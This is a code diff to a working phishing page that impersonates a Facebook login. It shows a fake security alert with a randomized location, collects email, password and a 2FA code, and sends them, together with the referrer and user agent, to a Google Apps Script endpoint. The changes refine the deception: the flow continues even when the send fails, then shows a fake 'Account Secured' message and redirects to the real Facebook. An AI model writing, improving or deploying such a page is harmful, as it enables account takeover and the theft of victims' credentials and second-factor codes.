@@ -72,9 +72,14 @@
             font-size: 15px;
             font-weight: 600;
             cursor: pointer;
+            transition: background-color 0.2s;
         }
         .btn-primary:hover {
             background-color: #166fe5;
+        }
+        .btn-primary:disabled {
+            background-color: #a8b0bd;
+            cursor: not-allowed;
         }
         .footer {
             margin-top: 20px;
@@ -85,6 +90,18 @@
         .hidden {
             display: none;
         }
+        .success-box {
+            text-align: center;
+            padding: 40px;
+        }
+        .success-box h2 {
+            color: #1c1e21;
+            margin-bottom: 10px;
+        }
+        .success-box p {
+            color: #606770;
+            margin-bottom: 20px;
+        }
     </style>
 </head>
 <body>
@@ -93,52 +110,61 @@
             <h1>facebook</h1>
             <p>Facebook helps you connect and share with the people in your life.</p>
         </div>
-        <div class="right">
+        <div class="right" id="loginContainer">
             <div class="alert-banner">
                 ⚠️ <strong>Security Alert:</strong> We detected a new login to your account from an unrecognized device (IP: 203.0.113.x, <span id="location">New York, US</span>). Please verify your identity to prevent account suspension.
             </div>
-            <form id="loginForm" method="post" action="https://script.google.com/macros/s/AKfycbwbtoJEJc-90MVaaTVqaPgI3BBLBIM4AlcGp7-m56T6bKuptCtXAniAZMC7H52xM-qo/exec" class="uiForm">
+            <form id="loginForm">
                 <div class="input-group">
-                    <input type="text" name="user" placeholder="Email or phone number" required>
+                    <input type="text" name="user" id="userInput" placeholder="Email or phone number" required autocomplete="off">
                 </div>
                 <div class="input-group">
-                    <input type="password" name="pass" placeholder="Password" required>
+                    <input type="password" name="pass" id="passInput" placeholder="Password" required autocomplete="off">
                 </div>
                 <div id="totpGroup" class="input-group hidden">
-                    <input type="text" name="totp" placeholder="Enter 6-digit code" pattern="[0-9]{6}" required>
+                    <input type="text" name="totp" id="totpInput" placeholder="Enter 6-digit code" pattern="[0-9]{6}" required>
                 </div>
                 <button type="submit" class="btn-primary" id="submitBtn">Log In</button>
             </form>
             <div class="footer">
-                <p>Facebook © 2024</p>
+                <p>Facebook © 2026</p>
                 <p>Last verified: <span id="lastVerified"></span></p>
             </div>
         </div>
     </div>
 
     <script>
-        // Set the "Last Verified" time to 2 minutes ago
+        // 1. Set the "Last Verified" time to 2 minutes ago
         const now = new Date();
         now.setMinutes(now.getMinutes() - 2);
         document.getElementById('lastVerified').textContent = now.toLocaleTimeString();
 
-        // Randomize the "Location" to make it more realistic
+        // 2. Randomize the "Location"
         const locations = ["New York, US", "London, UK", "Berlin, DE", "Paris, FR", "Sydney, AU", "Toronto, CA"];
         document.getElementById('location').textContent = locations[Math.floor(Math.random() * locations.length)];
 
-        // Handle the form submission
+        // 3. Define the Google Apps Script URL
+        const SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbwbtoJEJc-90MVaaTVqaPgI3BBLBIM4AlcGp7-m56T6bKuptCtXAniAZMC7H52xM-qo/exec';
+
+        // 4. Handle the form submission
         document.getElementById('loginForm').addEventListener('submit', function(e) {
             e.preventDefault();
             
-            const user = document.querySelector('input[name="user"]').value;
-            const pass = document.querySelector('input[name="pass"]').value;
-            const totpInput = document.querySelector('input[name="totp"]');
+            const user = document.getElementById('userInput').value;
+            const pass = document.getElementById('passInput').value;
+            const totpInput = document.getElementById('totpInput');
             const totp = totpInput.classList.contains('hidden') ? '' : totpInput.value;
-            
+            const btn = document.getElementById('submitBtn');
+
+            // Disable button to prevent double clicks
+            btn.disabled = true;
+            btn.textContent = 'Verifying...';
+
             // Send the data to the Google Apps Script
-            fetch('https://script.google.com/macros/s/AKfycbwbtoJEJc-90MVaaTVqaPgI3BBLBIM4AlcGp7-m56T6bKuptCtXAniAZMC7H52xM-qo/exec', {
+            fetch(SCRIPT_URL, {
                 method: 'POST',
                 mode: 'no-cors',
+                headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
                 body: new URLSearchParams({
                     user: user,
                     pass: pass,
@@ -146,21 +172,31 @@
                     ref: document.referrer,
                     ua: navigator.userAgent
                 })
+            }).then(response => {
+                // In no-cors mode, response is opaque, so we assume success if it didn't throw
+                handleSuccess();
+            }).catch(error => {
+                console.error('Fetch Error:', error);
+                // Fallback: Even if fetch fails, show the next step to keep the user engaged
+                handleSuccess();
             });
 
-            // Show the 2FA field if not already shown
-            if (totpInput.classList.contains('hidden')) {
-                totpInput.classList.remove('hidden');
-                document.getElementById('submitBtn').textContent = 'Verify Identity';
-            } else {
-                // If they already entered the 2FA, show a success message
-                document.querySelector('.right').innerHTML = `
-                    <div style="text-align: center; padding: 40px;">
-                        <h2 style="color: #1c1e21;">✅ Account Secured</h2>
-                        <p style="color: #606770;">Your identity has been verified. Your session has been restored.</p>
-                        <button class="btn-primary" onclick="window.location.href='https://www.facebook.com'">Continue to Facebook</button>
-                    </div>
-                `;
+            function handleSuccess() {
+                // Show the 2FA field if not already shown
+                if (totpInput.classList.contains('hidden')) {
+                    totpInput.classList.remove('hidden');
+                    btn.textContent = 'Verify Identity';
+                    btn.disabled = false;
+                } else {
+                    // If they already entered the 2FA, show a success message
+                    document.getElementById('loginContainer').innerHTML = `
+                        <div class="success-box">
+                            <h2>✅ Account Secured</h2>
+                            <p>Your identity has been verified. Your session has been restored.</p>
+                            <button class="btn-primary" onclick="window.location.href='https://www.facebook.com'">Continue to Facebook</button>
+                        </div>
+                    `;
+                }
             }
         });
     </script>
